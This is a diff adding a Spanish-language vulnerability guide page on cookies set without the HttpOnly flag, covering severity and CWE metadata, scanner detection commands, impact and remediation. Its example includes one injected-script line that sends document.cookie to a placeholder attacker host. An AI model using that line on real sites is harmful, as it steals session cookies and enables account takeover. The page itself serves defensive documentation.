@@ -1,0 +1,50 @@
+---
+title: "Cookie sin HttpOnly"
+description: "Se define una cookie sin el atributo HttpOnly, así que los scripts que se ejecutan en la página, incluidos los inyectados, pueden leerla."
+vulnerability:
+  finding: "cookie-missing-httponly"
+  severity: "Medium"
+  tools: ["vulnapi","proxyaudit"]
+  owasp: [{"text":"OWASP API8:2023 Security Misconfiguration","href":"https://owasp.org/API-Security/editions/2023/en/0xa8-security-misconfiguration/"}]
+  cwe: [{"text":"CWE-1004: Sensitive Cookie Without 'HttpOnly' Flag","href":"https://cwe.mitre.org/data/definitions/1004.html"}]
+  checks: {"vulnapi":["misconfiguration.http_cookies_not_http_only"],"proxyaudit":["proxy.headers.cookie_flags"]}
+  cvss: {"score":"5.1","vector":"CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:A/VC:L/VI:L/VA:N/SC:N/SI:N/SA:N"}
+  tags: ["cookies"]
+---
+Se define una cookie sin el atributo HttpOnly, así que los scripts que se ejecutan en la página, incluidos los inyectados, pueden leerla.
+
+## Ejemplo
+
+Una cookie de sesión sin `HttpOnly` puede leerla cualquier script de la página, así que un solo fallo XSS la filtra:
+
+```http
+Set-Cookie: session=9f8e7d6c; Path=/; Secure              # script can read it
+// in an injected script
+fetch('https://evil.example/?c=' + document.cookie)
+```
+
+## ¿Cómo detectarla?
+
+### Con VulnAPI
+
+Para probar solo esta vulnerabilidad, selecciona sus comprobaciones con `--scans`:
+
+```bash
+vulnapi scan curl [url] --scans misconfiguration.http_cookies_not_http_only
+```
+
+### Con ProxyAudit
+
+Escanea el proxy inverso o el API gateway:
+
+```bash
+proxyaudit scan [url]
+```
+
+## ¿Cuál es el impacto?
+
+Un fallo de cross-site scripting se convierte en robo de sesión: el JavaScript inyectado lee la cookie mediante `document.cookie` y la envía al atacante.
+
+## ¿Cómo remediarla?
+
+Define `HttpOnly` en todas las cookies que los scripts no necesiten, empezando por las de sesión: `Set-Cookie: session=abc123; HttpOnly; Secure; SameSite=Lax`.
